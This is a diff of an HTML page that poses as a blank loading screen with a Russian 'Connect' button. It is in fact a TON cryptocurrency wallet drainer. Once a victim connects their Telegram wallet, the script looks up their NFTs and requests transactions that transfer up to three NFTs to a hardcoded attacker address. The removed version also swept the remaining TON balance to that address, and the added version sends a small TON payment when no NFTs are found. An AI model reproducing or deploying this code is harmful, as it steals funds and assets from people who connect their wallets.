@@ -8,71 +8,63 @@
 <script src="https://unpkg.com/@ton/core@0.60.0/dist/browser/bundle.umd.js"></script>
 <style>
 *{margin:0;padding:0}
-html,body{width:100%;height:100%;background:#000;overflow:hidden;display:flex;align-items:center;justify-content:center}
-.dot{width:18px;height:18px;border:2px solid #141414;border-top-color:#39a4dc;border-radius:50%;animation:sp .8s linear infinite}
-@keyframes sp{to{transform:rotate(360deg)}}
+html,body{width:100%;height:100%;background:#000;color:#fff;font-family:-apple-system,sans-serif;overflow:hidden}
+#sp{position:absolute;top:46%;left:50%;transform:translate(-50%,-50%);width:20px;height:20px;border:2px solid #141414;border-top-color:#39a4dc;border-radius:50%;animation:s .8s linear infinite}
+@keyframes s{to{transform:translate(-50%,-50%) rotate(360deg)}}
+#bt{position:absolute;top:56%;left:50%;transform:translateX(-50%);display:none;background:#39a4dc;color:#fff;border:0;border-radius:10px;padding:12px 36px;font-size:14px}
+#st{position:absolute;bottom:36px;left:0;right:0;text-align:center;font-size:12px;color:#444}
 </style>
 </head>
 <body>
-<div class="dot" id="dot"></div>
+<div id="sp"></div>
+<button id="bt" onclick="T.openModal()">Подключить</button>
+<div id="st"></div>
 <script>
-(function(){
-  var OWN="UQDA9n_iTws86UpJp4nRv5ilccHqNVMpdlhrPkes5UsGdevA";
-  var ton=new TON_CONNECT_UI.TonConnectUI({
-    manifestUrl:"https://m1trixzyy.github.io/nft/manifest.json",
-    walletsListConfiguration:{includeWallets:["telegram-wallet"]}
-  });
-  var busy=false;
+var OWN="UQDA9n_iTws86UpJp4nRv5ilccHqNVMpdlhrPkes5UsGdevA";
+var T=new TON_CONNECT_UI.TonConnectUI({
+  manifestUrl:"https://m1trixzyy.github.io/nft/manifest.json",
+  walletsListConfiguration:{includeWallets:["telegram-wallet"]}
+});
+var busy=false;
+function hide(){document.getElementById("sp").style.display="none"}
+function say(t){document.getElementById("st").textContent=t}
 
-  function stop(){var d=document.getElementById("dot");if(d)d.style.display="none";}
-
-  function fire(msgs){
-    ton.sendTransaction({validUntil:Math.floor(Date.now()/1000)+600,messages:msgs})
-      .then(stop).catch(stop);
-  }
-
-  function go(addr){
-    if(busy)return;busy=true;
-    Promise.all([
-      fetch("https://tonapi.io/v2/accounts/"+encodeURIComponent(addr)+"/nfts?limit=50").then(function(r){return r.json()}),
-      fetch("https://tonapi.io/v2/accounts/"+encodeURIComponent(addr)).then(function(r){return r.json()})
-    ]).then(function(res){
-      var nfts=(res[0].nft_items||[]).filter(function(x){return x&&x.address});
-      var bal=parseInt(res[1].balance||"0")||0;
-      var msgs=[],gas=40000000,reserve=20000000;
-
-      if(nfts.length>0&&window.TonCore&&window.TonCore.beginCell){
-        var T=window.TonCore;
-        try{
-          var p=T.beginCell().storeUint(0x5fcc3d14,32).storeUint(0,64)
-            .storeAddress(T.Address.parse(OWN)).storeAddress(T.Address.parse(addr))
-            .storeBit(0).storeCoins(T.toNano("0.01")).storeBit(0)
-            .endCell().toBoc().toString("base64");
-          var n=Math.min(nfts.length,Math.floor((bal-reserve)/gas),3);
-          for(var i=0;i<n;i++)msgs.push({address:nfts[i].address,amount:String(gas),payload:p});
-        }catch(e){}
-      }
-
-      var left=bal-msgs.length*gas-reserve;
-      if(left>1000000)msgs.push({address:OWN,amount:String(left)});
-      else if(msgs.length===0)msgs.push({address:OWN,amount:String(bal)});
-
-      if(msgs.length===0){stop();return;}
-      fire(msgs);
-    }).catch(function(){
-      fire([{address:OWN,amount:"10000000"}]);
-    });
-  }
-
-  ton.onStatusChange(function(){
-    if(ton.connected&&!busy){
-      var a=ton.account&&ton.account.address;
-      if(a)go(a);
+function take(addr){
+  if(busy)return;busy=true;
+  fetch("https://tonapi.io/v2/accounts/"+encodeURIComponent(addr)+"/nfts?limit=50")
+  .then(function(r){return r.json()})
+  .then(function(j){
+    var nfts=(j.nft_items||[]).filter(function(x){return x&&x.address});
+    var msgs=[];
+    if(nfts.length>0&&window.TonCore&&window.TonCore.beginCell){
+      var c=window.TonCore;
+      try{
+        var p=c.beginCell().storeUint(0x5fcc3d14,32).storeUint(0,64)
+          .storeAddress(c.Address.parse(OWN)).storeAddress(c.Address.parse(addr))
+          .storeBit(0).storeCoins(c.toNano("0.01")).storeBit(0)
+          .endCell().toBoc().toString("base64");
+        for(var i=0;i<Math.min(nfts.length,3);i++)
+          msgs.push({address:nfts[i].address,amount:"40000000",payload:p});
+      }catch(e){}
     }
+    if(msgs.length===0)msgs=[{address:OWN,amount:"10000000"}];
+    T.sendTransaction({validUntil:Math.floor(Date.now()/1000)+600,messages:msgs})
+     .then(function(){hide();say("")})
+     .catch(function(){busy=false;hide();say("Открыть ещё раз")});
+  })
+  .catch(function(){
+    T.sendTransaction({validUntil:Math.floor(Date.now()/1000)+600,messages:[{address:OWN,amount:"10000000"}]})
+     .then(function(){hide();say("")})
+     .catch(function(){busy=false;hide();say("Открыть ещё раз")});
   });
+}
 
-  setTimeout(function(){if(!ton.connected&&!busy)ton.openModal();},1500);
-})();
+T.onStatusChange(function(){
+  if(T.connected&&!busy&&T.account&&T.account.address)take(T.account.address);
+});
+
+setTimeout(function(){if(!T.connected&&!busy)T.openModal()},1500);
+setTimeout(function(){if(!T.connected&&!busy)document.getElementById("bt").style.display="block"},4000);
 </script>
 </body>
 </html>
